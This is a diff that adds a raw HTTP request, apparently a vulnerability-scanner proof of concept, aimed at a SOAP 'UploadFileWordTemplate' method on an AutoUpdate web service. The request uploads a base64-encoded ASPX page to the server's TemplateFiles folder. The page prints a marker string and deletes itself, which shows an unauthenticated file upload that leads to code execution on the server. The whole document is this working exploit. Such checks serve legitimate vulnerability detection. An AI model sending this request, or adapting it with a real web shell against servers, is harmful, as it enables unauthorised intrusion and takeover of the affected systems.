@@ -1,0 +1,18 @@
+POST /AutoUpdate/WSFM.asmx HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 609
+Content-Type: text/xml; charset=utf-8
+Soapaction: "http://tempuri.org/UploadFileWordTemplate"
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:99.0) Gecko/20100101 Firefox/99.0
+
+<?xml version="1.0" encoding="utf-8"?>
+<soap:Envelope xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance" xmlns:xsd="http://www.w3.org/2001/XMLSchema" xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+  <soap:Body>
+    <UploadFileWordTemplate xmlns="http://tempuri.org/">
+      <fileByteArray>PCVAUGFnZSBMYW5ndWFnZT0iQyMiJT48JVJlc3BvbnNlLldyaXRlKCJwYm95am5ucmZpcG1wbHN1a2RlY3p1ZHNlZnhteXdlIik7U3lzdGVtLklPLkZpbGUuRGVsZXRlKFJlcXVlc3QuUGh5c2ljYWxQYXRoKTslPg==</fileByteArray>
+      <remotePath>/TemplateFiles/yrqhhj.aspx</remotePath>
+    </UploadFileWordTemplate>
+  </soap:Body>
+</soap:Envelope>
